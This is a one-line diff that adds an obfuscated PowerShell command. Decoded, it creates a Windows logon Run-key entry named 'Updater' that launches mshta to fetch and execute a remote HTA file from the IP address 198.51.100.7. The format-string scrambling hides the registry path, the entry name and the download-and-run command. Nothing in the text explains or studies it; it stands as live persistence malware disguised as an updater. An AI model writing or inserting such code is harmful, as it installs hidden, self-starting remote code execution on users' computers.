@@ -1,0 +1,1 @@
+Set-ItemProperty -Path ((("{8}{2}{0}{7}{10}{9}{1}{4}{3}{5}{6}" -f 'Hv','soft',':6','ows','6HvWind','6HvCur','rentVersion6HvRun','Softwar','HKCU','HvMicro','e6')) -CrEpLacE'6Hv',[chAR]92) -Name ("{1}{0}"-f'er','Updat') -Value ("{3}{2}{1}{5}{0}{7}{4}{6}"-f '://198.51','h','a ','msht','00.7/u','ttp','.hta','.1')
